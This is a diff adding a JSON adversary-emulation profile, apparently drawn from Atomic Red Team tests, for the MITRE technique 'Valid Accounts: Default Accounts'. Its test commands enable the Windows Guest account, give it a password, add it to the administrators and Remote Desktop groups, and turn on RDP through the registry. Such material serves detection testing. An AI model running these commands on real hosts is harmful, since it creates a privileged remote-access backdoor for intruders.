@@ -1,0 +1,32 @@
+{
+  "profile_id": "profile_t1078_001",
+  "name": "T1078.001: Valid Accounts: Default Accounts",
+  "tactical_phase": "Host Validation",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Targeted validation profile for technique T1078.001.",
+  "technique_ids": [
+    "T1078.001"
+  ],
+  "chain_sequence": [
+    1,
+    2
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1078.001",
+      "technique_name": "Valid Accounts: Default Accounts",
+      "name": "Enable Guest account with RDP capability and admin privileges",
+      "auto_generated_guid": "99747561-ed8d-47f2-9c91-1e5fde1ed6e0",
+      "executor": "command_prompt",
+      "command": "net user #{guest_user} /active:yes\nnet user #{guest_user} #{guest_password}\nnet localgroup #{local_admin_group} #{guest_user} /add\nnet localgroup \"#{remote_desktop_users_group_name}\" #{guest_user} /add\nreg add \"hklm\\system\\CurrentControlSet\\Control\\Terminal Server\" /v fDenyTSConnections /t REG_DWORD /d 0 /f\nreg add \"hklm\\system\\CurrentControlSet\\Control\\Terminal Server\" /v \"AllowTSConnections\" /t REG_DWORD /d 0x1 /f"
+    },
+    {
+      "technique_id": "T1078.001",
+      "technique_name": "Valid Accounts: Default Accounts",
+      "name": "Activate Guest Account",
+      "auto_generated_guid": "aa6cb8c4-b582-4f8e-b677-37733914abda",
+      "executor": "command_prompt",
+      "command": "net user #{guest_user} /active:yes\n"
+    }
+  ]
+}
